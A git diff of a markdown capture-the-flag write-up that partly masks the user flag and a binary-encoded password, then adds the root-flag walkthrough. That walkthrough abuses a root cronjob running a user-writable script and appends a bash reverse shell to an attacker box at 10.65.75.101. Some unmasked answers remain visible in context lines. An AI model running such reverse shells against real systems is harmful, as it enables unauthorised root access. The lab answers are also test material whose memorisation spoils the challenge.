@@ -277,7 +277,7 @@ wrote extracted data to "secrettext.txt".
 cat secrettext.txt 
 username:boring
 password:
-01101001 01100011 01101111 01101110 01110110 01100101 01110010 01110100 01100101 01100100 01101101 01111001 01110000 01100001 01110011 01110011 01110111 01101111 01110010 01100100 01110100 01101111 01100010 01101001 01101110 01100001 01110010 01111001
+01101001 01100011 ******** ******** ******** ******** ******** ******** ******** ******** 01101101 01111001 01110000 01100001 ******** ******** ******** ******** 01110010 01100100 01110100 ******** 01100010 01101001 01101110 01100001 01110010 ********
 ```
 Used CyberChef's Data format > "From Binary" recipe to convert the above binary value to plain text. 
 <br/>
@@ -309,15 +309,107 @@ drwxrwxr-x 3 boring boring 4096 Jun 14  2020 .local
 
 cat user.txt
 User Flag But It Seems Wrong Like It`s Rotated Or Something
-synt{a0jvgf33zfa0ez4y}
+synt{a0**************}
+
 ```
 
 "unrotated" this key using CyberChef - synt{a0jvgf33zfa0ez4y}. Used "ROT13" recipe (after searching "rotate") in CyberChef's top left search box:   
 flag{n0**************}
-<br />
+<br /><br />
+
+
 
 #### Q: What is the root flag?
-A: 
+A: flag{63a9f0**************************}
+
+
+The description of the room at the top of the page mentions "a vulnerable cronjob", so it made sense to examine /etc/: 
+
+```bash 
+boring@kral4-PC:/$ cd /etc
+boring@kral4-PC:/etc$ cat crontab
+#...
+SHELL=/bin/sh
+PATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin
+
+# m h dom mon dow user	command
+17 *	* * *	root    cd / && run-parts --report /etc/cron.hourly
+25 6	* * *	root	test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.daily )
+47 6	* * 7	root	test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.weekly )
+52 6	1 * *	root	test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.monthly )
+#
+* *    * * *   root    cd /var/www/ && sudo bash .mysecretcronjob.sh
+```
+cron jobs file (crontab) revealed that the lower-priveleged user "boring" is able to run .mysecretcronjob.sh with elevated sudo priveleges. 
+
+```bash 
+boring@kral4-PC:/etc$ cd /var/www/
+boring@kral4-PC:/var/www$ ls -la
+total 16
+drwxr-xr-x  3 root   root   4096 Jun 15  2020 .
+drwxr-xr-x 14 root   root   4096 Jun 13  2020 ..
+drwxr-xr-x  4 root   root   4096 Jun 15  2020 html
+-rwxr-xr-x  1 boring boring   33 Jun 14  2020 .mysecretcronjob.sh
+boring@kral4-PC:/var/www$ cat .mysecretcronjob.sh 
+#!/bin/bash
+# i will run as root
+```
+The "-rwxr-xr-x" permissions for .mysecretcronjob.sh show that anyone (user, group AND others) can exectute the file "x". Furthermore, the "user" has write access as well. 
+
+Started netcat lister in a separate Terminal tab on AttackBox: 
+```bash 
+nc -lvnp 9876 
+```
+
+Searched up "bash + reverse shell" and found this command: 
+```bash 
+bash -i >& /dev/tcp/THM-CTF-AtkBox-IP/PORT-AtkBox-is-listening-on 0>&1   
+#bash -i >& /dev/tcp/10.65.75.101/9876 0>&1
+```
+
+Back on the target Lab Machine via SSH, appended the above line to the .mysecretcronjob.sh file referenced in the crontab file: 
+```bash 
+boring@kral4-PC:/var/www$ echo "bash -i >& /dev/tcp/10.65.75.101/9876 0>&1" >> .mysecretcronjob.sh 
+boring@kral4-PC:/var/www$ cat .mysecretcronjob.sh 
+#!/bin/bash
+# i will run as root
+bash -i >& /dev/tcp/10.65.75.101/9876 0>&1
+```
+
+Switched to my nc listener on the AttackBox machine: 
+```bash 
+#//root@19.65.75.101:/ # nc -lvnp 9876 
+root@kral4-PC:/# cd /root
+root@kral4-PC:~# ls -la
+total 40
+drwx------  5 root root 4096 Jun 15  2020 .
+drwxr-xr-x 23 root root 4096 Jun 15  2020 ..
+-rw-------  1 root root    2 Nov 30 11:57 .bash_history
+-rw-r--r--  1 root root 3136 Jun 15  2020 .bashrc
+drwx------  2 root root 4096 Jun 13  2020 .cache
+drwx------  3 root root 4096 Jun 13  2020 .gnupg
+drwxr-xr-x  3 root root 4096 Jun 13  2020 .local
+-rw-r--r--  1 root root  148 Aug 17  2015 .profile
+-rw-r--r--  1 root root   39 Jun 15  2020 .root.txt
+-rw-r--r--  1 root root   66 Jun 14  2020 .selected_editor
+root@kral4-PC:~# cat  .root.txt
+
+flag{63a9f0**************************}
+```
+
+## Conclusion 
+
+Encoding != Encryption;  
+Hidden tags / Comments in code == bad;  
+Loose / Misconfigured permissions == bad; 
+
+
+
+
+
+
+
+
 
 
 
